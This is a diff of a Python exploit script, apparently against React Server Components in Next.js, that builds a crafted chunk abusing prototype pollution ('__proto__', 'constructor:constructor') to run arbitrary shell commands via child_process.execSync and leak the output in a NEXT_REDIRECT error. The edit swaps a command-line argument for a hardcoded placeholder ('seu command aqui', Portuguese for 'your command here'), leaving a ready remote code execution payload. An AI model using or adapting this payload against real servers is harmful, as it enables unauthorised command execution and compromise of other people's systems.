@@ -4,7 +4,7 @@ import sys
 import json
 
 BASE_URL = sys.argv[1] 
-EXECUTABLE = sys.argv[2] if len(sys.argv) > 2 else "truncate -s 0 /tmp/react_hacked"
+cmd = "seu command aqui"
 
 crafted_chunk = {
     "then": "$1:__proto__:then",
@@ -12,9 +12,9 @@ crafted_chunk = {
     "reason": -1,
     "value": '{"then": "$B0"}',
     "_response": {
-        "_prefix": f"var res = process.mainModule.require('child_process').execSync('{EXECUTABLE}',{{'timeout':5000}}).toString().trim(); throw Object.assign(new Error('NEXT_REDIRECT'), {{digest:`${{res}}`}});",
+        "_prefix": f"var res = process.mainModule.require('child_process').execSync('{cmd}',{{'timeout':5000}}).toString().trim(); throw Object.assign(new Error('NEXT_REDIRECT'), {{digest:`${{res}}`}});",
         # If you don't need the command output, you can use this line instead:
-        # "_prefix": f"process.mainModule.require('child_process').execSync('{EXECUTABLE}');",
+        # "_prefix": f"process.mainModule.require('child_process').execSync('{cmd}');",
         "_formData": {
             "get": "$1:constructor:constructor",
         },
